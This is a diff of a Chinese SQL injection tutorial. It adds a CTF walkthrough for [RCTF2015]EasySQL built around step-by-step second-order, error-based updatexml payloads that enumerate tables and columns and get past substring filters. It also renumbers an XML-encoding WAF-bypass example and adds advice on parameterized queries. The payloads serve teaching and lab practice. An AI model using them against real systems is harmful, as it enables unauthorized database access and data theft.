@@ -719,6 +719,74 @@ S3cure.cwcsgt05ikji0n1f2qlzn5118sek29.burpcollaborator.net
 
 二阶 SQL 注入通常发生在这样的场景中：开发者已经知道存在 SQL 注入漏洞，因此在把输入最初写入数据库时就对它做了安全处理。之后这些数据被取出使用时，开发者会认为它们是安全的，因为此前已经安全地存入数据库了。但此时的处理方式并不安全，因为开发者错误地认为这些数据可信。
 
+## 例 15：例 [RCTF2015]EasySQL
+
+题目链接：https://buuoj.cn/challenges#[RCTF2015]EasySQL
+
+注册一个 `1"` 账号
+
+![2026_12_23_2.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_23_2.png)
+
+登录之后修改密码，发现sql语句报错，并且用户名使用双引号闭合的
+
+![2026_12_23_3.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_23_3.png)
+
+重新注册如下用户，并且登录，修改密码，成功报错出当前数据库下的表
+
+```sql
+1"||(updatexml(1,concat(0x7e,(select(group_concat(table_name))from(information_schema.tables)where(table_schema=database()))),1))#
+```
+
+![2026_12_23_4.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_23_4.png)
+
+新注册如下用户，并且登录，修改密码，成功报错出flag表下面的字段
+
+```sql
+1"||(updatexml(1,concat(0x7e,(select(group_concat(column_name))from(information_schema.columns)where(table_name='flag'))),1))#
+```
+
+![2026_12_23_5.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_23_5.png)
+
+发现flag表的flag是假的
+
+```sql
+1"||(updatexml(1,concat(0x7e,(select(group_concat(flag))from(flag))),1))#
+```
+
+![2026_12_23_6.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_23_6.png)
+
+换users表试试，找到flag相关字段real_flag_1s_her
+
+```sql
+1"||(updatexml(1,concat(0x7e,(select(group_concat(column_name))from(information_schema.columns)where(table_name='users'))),1))#
+```
+
+![2026_12_23_7.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_23_7.png)
+
+查询users表中的real_flag_1s_here字段内容，发现存在很多
+
+```sql
+1"||(updatexml(1,concat(0x7e,(select(group_concat(real_flag_1s_here))from(users))),1))#
+```
+
+![2026_12_23_8.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_23_8.png)
+
+那么使用regexp匹配f开头的内容，获取flag的前半段（报错注入通常有长度限制，最长输出32位）
+
+```sql
+1"||(updatexml(1,concat(0x7e,(select(group_concat(real_flag_1s_here))from(users)where(real_flag_1s_here)regexp('^f'))),1))#
+```
+
+![2026_12_23_9.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_23_9.png)
+
+由于substr、mid、left、right被过滤了，通过reverse反转字符可以获得后面部分内容
+
+```sql
+1"||(updatexml(1,concat(0x7e,reverse((select(group_concat(real_flag_1s_here))from(users)where(real_flag_1s_here)regexp('^f')))),1))#
+```
+
+![2026_12_23_10.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_23_10.png)
+
 ## 检查数据库
 
 SQL 语言的许多核心特性在各大主流数据库平台上实现方式相同，因此许多检测和利用 SQL 注入漏洞的方法在不同类型的数据库上工作方式也完全相同。
@@ -762,7 +830,7 @@ SELECT * FROM information_schema.tables
 
 这些内容会在服务器端完成解码，然后再传给 SQL 解释器。
 
-## 例 15：通过XML编码实现过滤环绕的SQL注入
+## 例 16：通过XML编码实现过滤环绕的SQL注入
 
 请求参数是 XML 格式的 SQL 注入，而且 WAF 会拦截明文关键字。因为 XML 解析器会把 `&#x53;` 这类数字字符引用还原成 S，所以十六进制或十进制编码能绕过过滤器。
 
@@ -773,3 +841,30 @@ SELECT * FROM information_schema.tables
 ```
 
 ![2026_12_23_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_23_1.png)
+
+## 如何防止 SQL 注入
+
+你可以在查询中使用参数化查询而不是在查询内拼接，从而防止大多数 SQL 注入实例。这些参数化查询也被称为“预备语句”。
+
+以下代码易受SQL注入攻击，因为用户输入直接被拼接到查询中：
+
+```java
+String query = "SELECT * FROM products WHERE category = '"+ input + "'";
+Statement statement = connection.createStatement();
+ResultSet resultSet = statement.executeQuery(query);
+```
+
+您可以以一种方式重写此代码，以防止用户输入干扰查询结构：
+
+```java
+PreparedStatement statement = connection.prepareStatement("SELECT * FROM products WHERE category = ?");
+statement.setString(1, input);
+ResultSet resultSet = statement.executeQuery();
+```
+
+你可以在任何情况下使用带参数的查询，比如查询中出现不可信任输入作为数据的情况，包括 WHERE 子句，以及 INSERT 或 UPDATE 语句中的值。它们不能用于处理查询其他部分的不受信任输入，例如表或列名，或 ORDER BY 子句。将不受信任数据放入查询部分的应用功能需要采取不同的方法，例如：
+
+- 将允许的输入值列入白名单。
+- 使用不同的逻辑来实现所需的行为。
+
+为了使参数化查询有效防止 SQL 注入，查询中使用的字符串必须始终是硬编码的常量。它绝不能包含任何来源的变量数据。不要被诱惑逐个案例判断某个数据项目是否可信，对于被认为安全的案例，请继续在查询中使用字符串拼接。很容易在数据的可能来源上犯错，或者对其他代码的更改会污染可信数据。
